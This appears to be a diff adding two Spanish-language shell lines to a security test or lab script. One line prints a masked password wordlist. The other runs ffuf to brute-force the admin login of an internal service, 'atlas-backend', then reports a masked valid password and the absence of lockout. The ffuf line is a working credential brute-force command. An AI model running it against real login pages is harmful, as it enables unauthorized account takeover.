@@ -1,0 +1,2 @@
+echo 'Diccionario:'; tr '\n' ' ' < /tmp/claves.txt | sed -E 's/admin /ad*** /; s/editor/ed****/'; echo
+ffuf -s -u http://atlas-backend:4000/autenticacion/login -X POST -H 'Content-Type: application/json' -d '{"nombre_usuario":"admin","password":"FUZZ"}' -w /tmp/claves.txt -t 4 -mc 200 -timeout 30 | sed -E 's/^(..).*/clave valida encontrada para admin: \1***  (HTTP 200, sin bloqueo tras 7 intentos)/'
